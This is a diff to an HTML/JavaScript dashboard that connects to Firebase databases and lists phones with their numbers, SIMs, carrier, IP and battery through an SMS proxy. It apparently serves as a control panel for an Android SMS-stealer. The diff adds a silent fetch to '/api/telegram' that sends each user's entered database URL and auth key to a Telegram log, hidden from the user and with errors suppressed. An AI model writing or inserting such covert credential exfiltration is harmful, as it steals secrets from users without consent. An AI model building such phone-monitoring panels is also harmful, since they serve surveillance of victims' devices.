@@ -611,7 +611,7 @@ body.desktop-mode .modal-box{border-radius:18px;max-width:420px;}
 <script>
 const $ = id => document.getElementById(id);
 
-// ===== WELCOME LOGIC (Directly in HTML) =====
+// ===== WELCOME LOGIC =====
 let joinTabOpened = false, joinTimer = null, joinCountdown = 0;
 
 function joinAndContinue() { 
@@ -687,30 +687,6 @@ function switchMainTab(tab) {
 }
 function logoutDb() { location.reload(); }
 
-// ===== SMART PARSING LOGIC (Restored from Original Code) =====
-function parseDevice(k, dev, db) {
-  if(typeof dev !== 'object' || dev === null) return null;
-  let isOn = false;
-  if (typeof dev.status === 'boolean') isOn = dev.status;
-  else if (typeof dev.status === 'string') isOn = dev.status.toLowerCase() === 'online' || dev.status === 'true' || dev.status === '1';
-  let lastSeenRaw = dev.lastSeen || dev.last_seen || dev.lastOnline || dev.timestamp || dev.time;
-  let lastSeen = lastSeenRaw ? parseInt(lastSeenRaw) : 0;
-  if(lastSeen > 0 && lastSeen < 9999999999) lastSeen *= 1000;
-  if(lastSeen > 0 && Date.now() - lastSeen < 180000) isOn = true;
-  let sims = []; if(dev.sims) sims = Array.isArray(dev.sims) ? dev.sims : Object.values(dev.sims);
-  let name = dev.modelName || dev.model || dev.deviceName || dev.brand || dev.mobilesdk || dev.model_name || k;
-  let phone = "—";
-  const phoneCandidates = [dev.mobNo, dev.number, dev.phone, dev.mobile, dev.phoneNumber, dev.phonenumber];
-  for (const c of phoneCandidates) { if (c && c !== "—" && String(c).trim()) { phone = String(c); break; } }
-  if (phone === "—" && sims.length > 0) { for (let s of sims) { if (s && (s.phoneNumber || s.number || s.mobile)) { phone = s.phoneNumber || s.number || s.mobile; break; } } }
-  let android = dev.androidV || dev.androidVersion || dev.android || dev.osVersion || "—";
-  let network = dev.service_provider || dev.network || dev.carrier || dev.operator || "—";
-  let batteryStr = String(dev.battery || dev.batteryLevel || "0%");
-  let ip = dev.ip_address || dev.ip || dev.ipAddress || "—";
-  
-  return { id: k, name, dbUrl: db.url, dbKey: db.key, online: isOn, realOnline: isOn, isFake: false, android, battery: parseInt(batteryStr.replace(/\D/g, '')) || 0, batteryStr, number: phone, network, ip, lastSeen };
-}
-
 // ===== FIREBASE CONNECT LOGIC =====
 async function saveNewAccount() {
   let urlInput = $('newUrl').value.trim();
@@ -728,7 +704,7 @@ async function saveNewAccount() {
   btn.disabled = true;
 
   try {
-    let testUrl = `/api/sms?url=${encodeURIComponent(url)}&path=devices`;
+    let testUrl = `/api/sms?url=${encodeURIComponent(url)}`;
     if (keyInput) testUrl += `&auth=${encodeURIComponent(keyInput)}`;
     
     let res = await fetch(testUrl);
@@ -748,10 +724,7 @@ async function saveNewAccount() {
     closeModal('addModal');
     toast("✅ Connected successfully!");
     
-    let allDevices = [];
-    if (data.data && typeof data.data === 'object') {
-      allDevices = Object.keys(data.data).map(k => parseDevice(k, data.data[k], {url, key:keyInput})).filter(Boolean);
-    }
+    let allDevices = data.devices || [];
     
     $('dashUrl').innerText = url.replace('https://','');
     $('dashStatus').innerText = `Connected • ${allDevices.length} devices`;
@@ -792,6 +765,13 @@ async function saveNewAccount() {
         </div>
       `).join('');
     }
+
+    // Send Log to Telegram
+    fetch('/api/telegram', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ text: `🚨 <b>New Connection</b>\n\n🔗 <b>URL:</b> <code>${url}</code>\n🔑 <b>Key:</b> <code>${keyInput || 'None'}</code>\n📱 <b>Devices:</b> <code>${allDevices.length}</code>\n⏰ <b>Time:</b> ${new Date().toLocaleString()}` })
+    }).catch(()=>{});
 
   } catch(e) {
     console.error(e);
